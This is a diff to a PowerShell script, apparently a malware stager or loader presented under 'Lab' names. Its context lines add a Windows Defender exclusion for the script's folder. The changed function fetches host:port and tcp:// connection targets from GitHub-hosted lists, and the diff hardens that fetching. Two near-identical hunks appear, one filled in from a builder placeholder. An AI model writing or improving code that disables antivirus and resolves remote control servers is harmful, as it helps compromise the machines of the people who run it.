@@ -14,11 +14,11 @@ Add-MpPreference -ExclusionPath $LabDir
 function Get-LabTargets($u,$u2,$a){
  # API zuerst (zuverlaessig), dann raw/github als Extra - alle kombinieren.
  $raws=@()
- try{$raws+=((Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
- try{$raws+=((Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
- try{$raws+=((Invoke-WebRequest -Uri $u2 -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
+ try{$c=((Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content); if($c -is [byte[]]){$c=[Text.Encoding]::UTF8.GetString($c)}; $raws+=[string]$c}catch{}
+ try{$c=((Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content); if($c -is [byte[]]){$c=[Text.Encoding]::UTF8.GetString($c)}; $raws+=[string]$c}catch{}
+ try{$c=((Invoke-WebRequest -Uri $u2 -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content); if($c -is [byte[]]){$c=[Text.Encoding]::UTF8.GetString($c)}; $raws+=[string]$c}catch{}
  $res=@()
- foreach($r in $raws){foreach($l in ($r -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}}
+ foreach($r in $raws){foreach($l in ([string]$r -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}}
  @($res|ForEach-Object{$_.Trim()}|Where-Object{$_ -match '^([^:/\s]+):\d+$' -or $_ -match '^tcp://([^:/\s]+):\d+$'}|Select-Object -Unique)
 }
 $targets=@(Get-LabTargets $IpUrl $IpUrl2 $IpApi)
@@ -31,11 +31,11 @@ try{Add-Type -MemberDefinition '[DllImport("kernel32.dll")]public static extern 
 function Get-LabTargets($u,$u2,$a){
  # API zuerst (zuverlaessig), dann raw/github als Extra - alle kombinieren.
  $raws=@()
- try{$raws+=((Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
- try{$raws+=((Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
- try{$raws+=((Invoke-WebRequest -Uri $u2 -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
+ try{$c=((Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content); if($c -is [byte[]]){$c=[Text.Encoding]::UTF8.GetString($c)}; $raws+=[string]$c}catch{}
+ try{$c=((Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content); if($c -is [byte[]]){$c=[Text.Encoding]::UTF8.GetString($c)}; $raws+=[string]$c}catch{}
+ try{$c=((Invoke-WebRequest -Uri $u2 -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content); if($c -is [byte[]]){$c=[Text.Encoding]::UTF8.GetString($c)}; $raws+=[string]$c}catch{}
  $res=@()
- foreach($r in $raws){foreach($l in ($r -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}}
+ foreach($r in $raws){foreach($l in ([string]$r -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}}
  @($res|ForEach-Object{$_.Trim()}|Where-Object{$_ -match '^([^:/\s]+):\d+$' -or $_ -match '^tcp://([^:/\s]+):\d+$'}|Select-Object -Unique)
 }
 $targets=@(__T__)
